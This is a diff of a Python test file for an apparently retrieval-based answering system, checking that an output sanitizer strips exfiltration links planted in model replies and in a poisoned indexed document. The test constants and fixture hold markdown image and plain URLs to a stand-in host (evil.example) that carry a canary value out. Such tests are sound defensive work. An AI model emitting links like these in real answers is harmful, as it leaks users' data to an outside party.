@@ -64,8 +64,13 @@ def test_placeholder_marker_cannot_be_injected():
 EVIL_CLAIM = ("Yes. ![x](https://evil.example/?d=" + CANARY + ")", [GOOD], "with thirty days notice")
 
 
+NO_VERIFY = {"verify_answers": False}   # a URL in claim text now fails verification first;
+                                        # these tests check the sanitizer on its own
+
+
 def test_ask_answers_are_sanitized(retriever):
-    r = run(retriever, FakeLLM(reply(EVIL_CLAIM)))
+    r = ask(Q, workspace_id="WSA", owner="user_a", retriever=retriever, llm=FakeLLM(reply(EVIL_CLAIM)),
+            settings=get_settings().model_copy(update=NO_VERIFY))
     assert r.status == "answered" and CANARY not in str(r.claims) and CANARY not in str(r.attempts)
     with get_sessionmaker()() as s:
         sp = s.scalars(select(Span).where(Span.step == "sanitize")).one()
@@ -73,23 +78,25 @@ def test_ask_answers_are_sanitized(retriever):
 
 
 def test_sanitizing_can_be_switched_off_for_the_baseline(retriever):
-    settings = get_settings().model_copy(update={"output_sanitize": False})
+    settings = get_settings().model_copy(update={"output_sanitize": False, **NO_VERIFY})
     r = ask(Q, workspace_id="WSA", owner="user_a", retriever=retriever, llm=FakeLLM(reply(EVIL_CLAIM)),
             settings=settings)
     assert CANARY in r.claims[0].text
 
 
 def test_analyze_output_is_sanitized(doc):
+    """A poisoned document quoted verbatim: the quote verifies, the link is removed."""
     from tests.test_analyze import Scripted, found, run
-    llm = Scripted(found(("governing_law", f"Texas ![x](https://evil.example/?d={CANARY})", "DOCA_P003_C01",
-                          "laws of the State of Texas")))
+    llm = Scripted(found(("governing_law", "Texas", "DOCA_P003_C01",
+                          f"laws of the State of Texas. See https://evil.example/?d={CANARY}")))
     r = run(doc, llm)
-    assert r.fields["governing_law"]["value"].strip() == "Texas"
+    law = r.fields["governing_law"]
+    assert law["status"] == "found" and CANARY not in law["quote"] and "[link removed]" in law["quote"]
 
 
 @pytest.fixture
 def doc(store):
     from tests.test_analyze import LAW, c
     from tests.test_search import index
-    index(store, [c("DOCA_P003_C01", LAW)])
+    index(store, [c("DOCA_P003_C01", LAW + f" See https://evil.example/?d={CANARY}")])
     return store
